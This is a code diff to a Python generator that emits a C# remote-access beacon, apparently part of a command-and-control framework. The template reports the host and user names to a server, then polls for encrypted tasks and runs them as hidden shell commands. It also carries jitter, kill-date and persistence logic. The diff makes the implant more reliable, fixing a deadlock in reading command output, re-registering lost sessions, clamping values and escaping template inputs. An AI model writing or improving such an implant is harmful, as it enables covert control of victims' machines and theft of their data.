@@ -16,6 +16,7 @@ TEMPLATE = r"""
 using System;
 using System.Collections.Generic;
 using System.Diagnostics;
+using System.Globalization;
 using System.IO;
 using System.Net;
 using System.Security.Cryptography;
@@ -45,6 +46,18 @@ internal static class SegfBeacon
         return b;
     }
 
+    private static double PInv(string s, double fallback)
+    {
+        double v;
+        return double.TryParse(s, NumberStyles.Float, CultureInfo.InvariantCulture, out v) ? v : fallback;
+    }
+
+    private static double ClampD(double v, double lo, double hi)
+    {
+        if (double.IsNaN(v) || double.IsInfinity(v)) return lo;
+        return Math.Max(lo, Math.Min(hi, v));
+    }
+
     private static byte[] Utf8(string s) { return Encoding.UTF8.GetBytes(s); }
     private static string FromUtf8(byte[] b) { return Encoding.UTF8.GetString(b); }
     private static string B64(byte[] b) { return Convert.ToBase64String(b); }
@@ -57,10 +70,13 @@ internal static class SegfBeacon
 
     private static byte[][] Derive(byte[] key)
     {
-        var enc = SHA256.Create(); var mac = SHA256.Create();
-        var e = enc.ComputeHash(Concat(key, Utf8("|segf-v2-enc")));
-        var m = mac.ComputeHash(Concat(key, Utf8("|segf-v2-mac")));
-        return new[] { e, m };
+        using (var enc = SHA256.Create())
+        using (var mac = SHA256.Create())
+        {
+            var e = enc.ComputeHash(Concat(key, Utf8("|segf-v2-enc")));
+            var m = mac.ComputeHash(Concat(key, Utf8("|segf-v2-mac")));
+            return new[] { e, m };
+        }
     }
 
     private static byte[] Concat(params byte[][] parts)
@@ -74,14 +90,19 @@ internal static class SegfBeacon
     private static string V2Encrypt(byte[] key, byte[] plain, byte[] aad)
     {
         var keys = Derive(key);
-        var aes = Aes.Create();
-        aes.Key = keys[0]; aes.Mode = CipherMode.CBC; aes.Padding = PaddingMode.PKCS7;
-        aes.GenerateIV();
-        var enc = aes.CreateEncryptor();
-        var ct = enc.TransformFinalBlock(plain, 0, plain.Length);
-        var h = new HMACSHA256(keys[1]);
-        var tag = h.ComputeHash(Concat(aad, aes.IV, ct));
-        return B64(Concat(new byte[] { 2 }, aes.IV, ct, tag));
+        using (var aes = Aes.Create())
+        {
+            aes.Key = keys[0]; aes.Mode = CipherMode.CBC; aes.Padding = PaddingMode.PKCS7;
+            aes.GenerateIV();
+            byte[] ct;
+            using (var enc = aes.CreateEncryptor())
+                ct = enc.TransformFinalBlock(plain, 0, plain.Length);
+            using (var h = new HMACSHA256(keys[1]))
+            {
+                var tag = h.ComputeHash(Concat(aad, aes.IV, ct));
+                return B64(Concat(new byte[] { 2 }, aes.IV, ct, tag));
+            }
+        }
     }
 
     private static byte[] V2Decrypt(byte[] key, byte[] blob, byte[] aad)
@@ -92,15 +113,18 @@ internal static class SegfBeacon
         var ct = new byte[ctLen]; Buffer.BlockCopy(blob, 17, ct, 0, ctLen);
         var tag = new byte[32]; Buffer.BlockCopy(blob, blob.Length - 32, tag, 0, 32);
         var keys = Derive(key);
-        var h = new HMACSHA256(keys[1]);
-        var expect = h.ComputeHash(Concat(aad, iv, ct));
+        byte[] expect;
+        using (var h = new HMACSHA256(keys[1]))
+            expect = h.ComputeHash(Concat(aad, iv, ct));
         bool ok = expect.Length == tag.Length;
         if (ok) { int d = 0; for (int i = 0; i < tag.Length; i++) d |= expect[i] ^ tag[i]; ok = d == 0; }
         if (!ok) throw new Exception("v2 MAC verification failed");
-        var aes = Aes.Create();
-        aes.Key = keys[0]; aes.IV = iv; aes.Mode = CipherMode.CBC; aes.Padding = PaddingMode.PKCS7;
-        var dec = aes.CreateDecryptor();
-        return dec.TransformFinalBlock(ct, 0, ct.Length);
+        using (var aes = Aes.Create())
+        {
+            aes.Key = keys[0]; aes.IV = iv; aes.Mode = CipherMode.CBC; aes.Padding = PaddingMode.PKCS7;
+            using (var dec = aes.CreateDecryptor())
+                return dec.TransformFinalBlock(ct, 0, ct.Length);
+        }
     }
 
     private static string JsonEscape(string s)
@@ -157,7 +181,10 @@ internal static class SegfBeacon
             foreach (var e in Outbox) ob.Add("\"" + B64(Utf8(e)) + "\"");
             var json = "{\"sid\":" + Sid + ",\"seq\":" + Seq + ",\"key\":\"" + B64(Key) +
                        "\",\"outbox\":[" + string.Join(",", ob.ToArray()) + "]}";
-            File.WriteAllText(StatePath, json);
+            string tmp = StatePath + ".tmp";
+            File.WriteAllText(tmp, json);
+            if (File.Exists(StatePath)) File.Replace(tmp, StatePath, null);
+            else File.Move(tmp, StatePath);
         }
         catch { }
     }
@@ -171,9 +198,10 @@ internal static class SegfBeacon
             var mSid = Regex.Match(txt, "\"sid\"\\s*:\\s*(\\d+)");
             var mSeq = Regex.Match(txt, "\"seq\"\\s*:\\s*(\\d+)");
             var mKey = Regex.Match(txt, "\"key\"\\s*:\\s*\"([^\"]+)\"");
-            if (!mSid.Success || !mKey.Success) return false;
+            if (!mSid.Success || !mSeq.Success || !mKey.Success) return false;
             Sid = int.Parse(mSid.Groups[1].Value);
-            Seq = mSeq.Success ? int.Parse(mSeq.Groups[1].Value) : 0;
+            Seq = int.Parse(mSeq.Groups[1].Value);
+            if (Sid <= 0 || Seq < 0) return false;
             Key = UnB64(mKey.Groups[1].Value);
             Outbox.Clear();
             var mOut = Regex.Match(txt, "\"outbox\"\\s*:\\s*\\[(.*)\\]\\s*\\}", RegexOptions.Singleline);
@@ -191,8 +219,9 @@ internal static class SegfBeacon
 
     private static void Register()
     {
-        var rng = RandomNumberGenerator.Create();
-        Key = new byte[32]; rng.GetBytes(Key);
+        byte[] freshKey = new byte[32];
+        using (var rng = RandomNumberGenerator.Create()) rng.GetBytes(freshKey);
+        Key = freshKey;
         string host = Environment.MachineName;
         string user = Environment.UserName;
         long ts = (long)(DateTime.UtcNow - new DateTime(1970, 1, 1, 0, 0, 0, DateTimeKind.Utc)).TotalSeconds;
@@ -217,10 +246,20 @@ internal static class SegfBeacon
         psi.CreateNoWindow = true;
         using (var p = Process.Start(psi))
         {
-            string o = p.StandardOutput.ReadToEnd();
-            string e = p.StandardError.ReadToEnd();
+            // Read both streams concurrently: sequential reads deadlock when
+            // the child fills the stderr pipe. Reader threads are .NET 4.0-safe.
+            string outText = "", errText = "";
+            var tOut = new Thread(() => { try { outText = p.StandardOutput.ReadToEnd(); } catch { } });
+            var tErr = new Thread(() => { try { errText = p.StandardError.ReadToEnd(); } catch { } });
+            tOut.IsBackground = true; tErr.IsBackground = true;
+            tOut.Start(); tErr.Start();
+            if (!p.WaitForExit(120000))
+            {
+                try { p.Kill(); } catch { }
+            }
             p.WaitForExit();
-            string all = (o + e).Trim();
+            tOut.Join(5000); tErr.Join(5000);
+            string all = (outText + errText).Trim();
             return all.Length == 0 ? "[no output]" : Truncate(all);
         }
     }
@@ -243,12 +282,12 @@ internal static class SegfBeacon
                        ",\"pid\":" + Process.GetCurrentProcess().Id + "}";
             }
             var mSleep = Regex.Match(c, "^sleep\\s+([0-9.]+)");
-            if (mSleep.Success) { Interval = double.Parse(mSleep.Groups[1].Value); LocalInterval = true; return "interval set to " + Interval; }
+            if (mSleep.Success) { Interval = ClampD(PInv(mSleep.Groups[1].Value, Interval), 0.0, 86400.0); LocalInterval = true; return "interval set to " + Interval; }
             var mJit = Regex.Match(c, "^jitter\\s+([0-9.]+)");
             if (mJit.Success)
             {
-                double j = double.Parse(mJit.Groups[1].Value);
-                Jitter = Math.Max(0.0, Math.Min(0.9, j));
+                double j = PInv(mJit.Groups[1].Value, Jitter);
+                Jitter = ClampD(j, 0.0, 0.9);
                 return "jitter set to " + Jitter;
             }
             if (c == "exit") { Stop = true; return "[exit requested]"; }
@@ -323,7 +362,7 @@ internal static class SegfBeacon
         return tasks;
     }
 
-    private static string BeaconOnce()
+    private static string BeaconOnce(bool retried = false)
     {
         if (KillReached()) throw new Exception("kill date reached");
         string aadText = "segf|" + Sid + "|" + Seq;
@@ -336,22 +375,29 @@ internal static class SegfBeacon
         catch (WebException we)
         {
             var hr = we.Response as HttpWebResponse;
-            if (hr != null && (int)hr.StatusCode == 404)
+            int code = hr != null ? (int)hr.StatusCode : 0;
+            if ((code == 404 || code == 409) && !retried)
             {
+                // Session lost (404) or sequence desync (409): re-register once,
+                // preserving queued outputs for the new session.
+                var saved = new List<string>(Outbox);
                 try { File.Delete(StatePath); } catch { }
                 Register();
-                return BeaconOnce();
+                Outbox.Clear(); Outbox.AddRange(saved);
+                return BeaconOnce(true);
             }
             throw;
         }
         var mD = Regex.Match(resp, "\"d\"\\s*:\\s*\"([^\"]+)\"");
         if (!mD.Success) throw new Exception("bad beacon response");
         string plain = FromUtf8(V2Decrypt(Key, UnB64(mD.Groups[1].Value), Utf8(aadText)));
+        var mInt = Regex.Match(plain, "\"interval\"\\s*:\\s*([0-9.]+)");
+        double newInterval = Interval;
+        if (mInt.Success) newInterval = ClampD(PInv(mInt.Groups[1].Value, Interval), 0.0, 86400.0);
         if (pending.Count > 0 && Outbox.Count >= pending.Count)
             Outbox.RemoveRange(0, pending.Count);
         Seq++;
-        var mInt = Regex.Match(plain, "\"interval\"\\s*:\\s*([0-9.]+)");
-        if (!LocalInterval && mInt.Success) Interval = double.Parse(mInt.Groups[1].Value);
+        if (!LocalInterval && mInt.Success) Interval = newInterval;
         SaveState();
         foreach (var task in ParseTasks(plain))
         {
@@ -384,7 +430,7 @@ internal static class SegfBeacon
                 if (KillReached()) break;
                 try { BeaconOnce(); } catch { }
                 if (Stop) break;
-                double wait = Interval * (1.0 + (rng.NextDouble() * 2.0 - 1.0) * Jitter);
+                double wait = ClampD(Interval * (1.0 + (rng.NextDouble() * 2.0 - 1.0) * Jitter), 0.0, 86400.0);
                 if (wait < 1.0) wait = 1.0;
                 Thread.Sleep((int)(wait * 1000));
             }
@@ -400,18 +446,67 @@ internal static class SegfBeacon
 """
 
 
-def render_cs_beacon(url: str, psk: bytes, *, interval: float = 60,
+def _norm_psk(psk: str | bytes) -> bytes:
+    """32-byte PSK: raw bytes pass through, anything else derives via psk_from
+    semantics (SHA-256) so generator and server always agree."""
+    if isinstance(psk, str):
+        from .protocol import psk_from
+
+        return psk_from(psk)
+    raw = bytes(psk)
+    if len(raw) == 32:
+        return raw
+    import hashlib
+
+    return hashlib.sha256(raw).digest()
+
+
+def _cs_escape(value: str) -> str:
+    out = []
+    for ch in value:
+        if ch == "\\":
+            out.append("\\\\")
+        elif ch == '"':
+            out.append('\\"')
+        elif ord(ch) < 0x20:
+            out.append(f"\\u{ord(ch):04x}")
+        else:
+            out.append(ch)
+    return "".join(out)
+
+
+def render_cs_beacon(url: str, psk: str | bytes, *, interval: float = 60,
                      jitter: float = 0.35, kill_hours: float = 0) -> str:
+    import math
+    import re as _re
+    import urllib.parse as _up
+
+    parsed = _up.urlsplit(url or "")
+    if parsed.scheme not in ("http", "https") or not parsed.netloc:
+        raise ValueError(f"beacon URL must be an absolute http(s) URL: {url!r}")
+    interval = float(interval)
+    jitter = float(jitter)
+    kill_hours = float(kill_hours)
+    if not math.isfinite(interval) or not (0 < interval <= 86400):
+        raise ValueError(f"interval must be finite and within (0, 86400], got {interval!r}")
+    if not math.isfinite(jitter) or not (0 <= jitter <= 0.9):
+        raise ValueError(f"jitter must be finite and within [0, 0.9], got {jitter!r}")
+    if not math.isfinite(kill_hours) or kill_hours < 0:
+        raise ValueError(f"kill_hours must be finite and >= 0, got {kill_hours!r}")
     kill_unix = int(time.time() + kill_hours * 3600) if kill_hours else 0
-    return (TEMPLATE
-            .replace("__URL__", url.rstrip("/"))
-            .replace("__PSKHEX__", psk.hex())
-            .replace("__INTERVAL__", repr(float(interval)))
-            .replace("__JITTER__", repr(float(jitter)))
-            .replace("__KILLUNIX__", str(kill_unix)))
+    values = {
+        "__URL__": _cs_escape(url.rstrip("/")),
+        "__PSKHEX__": _norm_psk(psk).hex(),
+        "__INTERVAL__": repr(interval),
+        "__JITTER__": repr(jitter),
+        "__KILLUNIX__": str(kill_unix),
+    }
+    # Single pass: substituted values are never re-scanned for placeholders.
+    return _re.sub(r"__URL__|__PSKHEX__|__INTERVAL__|__JITTER__|__KILLUNIX__",
+                   lambda m: values[m.group(0)], TEMPLATE)
 
 
-def write_cs_beacon(out: str | Path, url: str, psk: bytes, *, interval: float = 60,
+def write_cs_beacon(out: str | Path, url: str, psk: str | bytes, *, interval: float = 60,
                     jitter: float = 0.35, kill_hours: float = 0) -> Path:
     p = Path(out)
     p.parent.mkdir(parents=True, exist_ok=True)
